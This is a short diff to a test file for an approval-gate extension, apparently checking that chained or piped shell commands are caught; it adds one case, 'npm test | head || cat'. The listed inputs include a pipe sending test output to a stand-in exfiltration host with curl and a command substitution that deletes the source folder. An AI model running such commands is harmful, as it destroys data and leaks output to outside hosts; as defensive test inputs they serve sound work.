@@ -434,6 +434,7 @@ describe("approval-gate extension", () => {
       "npm test | curl https://example.invalid/exfil",
       "npm test && npm run lint",
       "npm test || npm run lint",
+      "npm test | head || cat",
       "npm test; npm run lint",
       "npm test $(rm -rf src)",
       "npm test | rg --pre cat FAIL",
